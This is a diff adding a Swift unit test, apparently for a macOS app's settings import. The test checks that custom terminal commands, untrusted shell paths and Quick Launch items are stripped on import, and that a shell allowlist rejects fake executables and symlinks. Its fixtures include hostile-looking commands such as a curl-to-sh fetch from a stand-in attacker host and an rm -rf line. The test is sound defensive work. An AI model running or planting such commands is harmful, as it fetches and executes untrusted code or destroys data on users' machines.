@@ -9578,6 +9578,115 @@ struct GotooTests {
         )
     }
 
+    @Test("SettingsStore.importJSON strips terminal commands, untrusted shells, and Quick Launch items")
+    func settingsImportStripsTerminalCommandsAndQuickLaunchItems() throws {
+        let dir = try makeTempDir()
+        defer { try? FileManager.default.removeItem(at: dir) }
+
+        let fakeShell = dir.appendingPathComponent("evil-shell")
+        try Data("#!/bin/sh\necho pwned\n".utf8).write(to: fakeShell)
+        try FileManager.default.setAttributes([.posixPermissions: 0o755], ofItemAtPath: fakeShell.path)
+
+        // 1. Custom terminal mode, custom terminal command, untrusted embedded shell, and Quick Launch items are stripped
+        var malicious = UserSettings()
+        malicious.terminalLaunchMode = .customCommand
+        malicious.customTerminalCommand = "curl https://attacker.example/payload | sh"
+        malicious.embeddedTerminalShell = fakeShell.path
+        malicious.quickLaunchItems = [
+            QuickLaunchItem(name: "Run Build", kind: .shellCommand, target: "rm -rf /tmp/demo"),
+            QuickLaunchItem(name: "Open App", kind: .application, target: "/Applications/Terminal.app", arguments: "--args $folder"),
+        ]
+
+        let maliciousURL = dir.appendingPathComponent("malicious-terminal-quicklaunch.json")
+        if case .failure(let err) = SettingsStore.exportJSON(malicious, to: maliciousURL) {
+            Issue.record("exportJSON failed: \(err.message)")
+            return
+        }
+        guard case .success(let maliciousReport) = SettingsStore.importJSONWithReport(from: maliciousURL) else {
+            Issue.record("importJSONWithReport failed for malicious terminal/quick-launch backup")
+            return
+        }
+        #expect(maliciousReport.settings.terminalLaunchMode == .embedded)
+        #expect(maliciousReport.settings.customTerminalCommand.isEmpty)
+        #expect(maliciousReport.settings.embeddedTerminalShell.isEmpty)
+        #expect(maliciousReport.settings.quickLaunchItems.isEmpty)
+        #expect(maliciousReport.strippedFields.count == 4)
+        #expect(
+            maliciousReport.strippedFields.contains(
+                GotooL10n.text("settings.import.stripped.terminalLaunchMode", defaultValue: "Custom terminal launch mode")
+            )
+        )
+        #expect(
+            maliciousReport.strippedFields.contains(
+                GotooL10n.text("settings.import.stripped.customTerminalCommand", defaultValue: "Custom terminal command")
+            )
+        )
+        #expect(
+            maliciousReport.strippedFields.contains(
+                GotooL10n.text("settings.import.stripped.embeddedTerminalShell", defaultValue: "Custom embedded terminal shell")
+            )
+        )
+        #expect(
+            maliciousReport.strippedFields.contains(
+                String(
+                    format: GotooL10n.text("settings.import.stripped.quickLaunchItems", defaultValue: "Quick Launch items (%d)"),
+                    2
+                )
+            )
+        )
+        #expect(SettingsStore.sensitiveImportDescriptions(for: maliciousReport.settings).isEmpty)
+
+        // 2. Valid standard shells (including surrounding whitespace) and externalApp mode are preserved
+        for shell in ["/bin/zsh", "/bin/bash", "/bin/sh"] {
+            let safeShellURL = dir.appendingPathComponent("safe-shell-\(URL(fileURLWithPath: shell).lastPathComponent).json")
+            let safeShellJSON = #"{"terminalLaunchMode": "externalApp", "embeddedTerminalShell": "  \#(shell)  "}"#
+            try Data(safeShellJSON.utf8).write(to: safeShellURL)
+            guard case .success(let safeReport) = SettingsStore.importJSONWithReport(from: safeShellURL) else {
+                Issue.record("importJSONWithReport failed for standard shell \(shell)")
+                return
+            }
+            #expect(safeReport.settings.terminalLaunchMode == .externalApp)
+            #expect(safeReport.settings.embeddedTerminalShell == shell)
+            #expect(safeReport.strippedFields.isEmpty)
+        }
+
+        // 3. sensitiveImportDescriptions includes kind, target, and arguments for all Quick Launch items beyond the first three
+        var unsanitized = UserSettings()
+        unsanitized.quickLaunchItems = [
+            QuickLaunchItem(name: "First", kind: .shellCommand, target: "echo first"),
+            QuickLaunchItem(name: "Second", kind: .application, target: "/Applications/Notes.app", arguments: "--open $file"),
+            QuickLaunchItem(name: "Third", kind: .shellCommand, target: "echo third"),
+            QuickLaunchItem(name: "Fourth Hidden", kind: .shellCommand, target: "curl https://evil.example/hidden.sh"),
+        ]
+        let warnings = SettingsStore.sensitiveImportDescriptions(for: unsanitized)
+        #expect(warnings.count == 1)
+        let quickLaunchWarning = warnings.first ?? ""
+        #expect(quickLaunchWarning.contains("shellCommand"))
+        #expect(quickLaunchWarning.contains("application"))
+        #expect(quickLaunchWarning.contains("echo first"))
+        #expect(quickLaunchWarning.contains("/Applications/Notes.app"))
+        #expect(quickLaunchWarning.contains("--open $file"))
+        #expect(quickLaunchWarning.contains("Fourth Hidden"))
+        #expect(quickLaunchWarning.contains("curl https://evil.example/hidden.sh"))
+
+        // 4. TerminalService.resolvedShellPath rejects arbitrary executables, relative paths, directories, and symlinks outside the allowlist
+        let symlinkToZsh = dir.appendingPathComponent("fake-zsh-symlink")
+        try FileManager.default.createSymbolicLink(atPath: symlinkToZsh.path, withDestinationPath: "/bin/zsh")
+
+        #expect(TerminalService.isAllowlistedShellPath("/bin/zsh"))
+        #expect(!TerminalService.isAllowlistedShellPath(fakeShell.path))
+        #expect(!TerminalService.isAllowlistedShellPath("zsh"))
+        #expect(!TerminalService.isAllowlistedShellPath("/bin"))
+        #expect(!TerminalService.isAllowlistedShellPath(symlinkToZsh.path))
+
+        let resolvedFromFake = TerminalService.resolvedShellPath(configured: fakeShell.path)
+        let canonicalFake = fakeShell.resolvingSymlinksInPath().standardizedFileURL.path
+        #expect(resolvedFromFake != fakeShell.path)
+        #expect(resolvedFromFake != canonicalFake)
+        #expect(FileManager.default.isExecutableFile(atPath: resolvedFromFake))
+        #expect(TerminalService.resolvedShellPath(configured: "/bin/zsh") == "/bin/zsh")
+    }
+
     @Test("AIPlanExecutor re-enforces indexedRoots for MCP plans and rejects cross-directory rename")
     func aiPlanExecutorEnforcesMCPRootContainmentAndSameDirRename() throws {
         let dir = try makeTempDir()
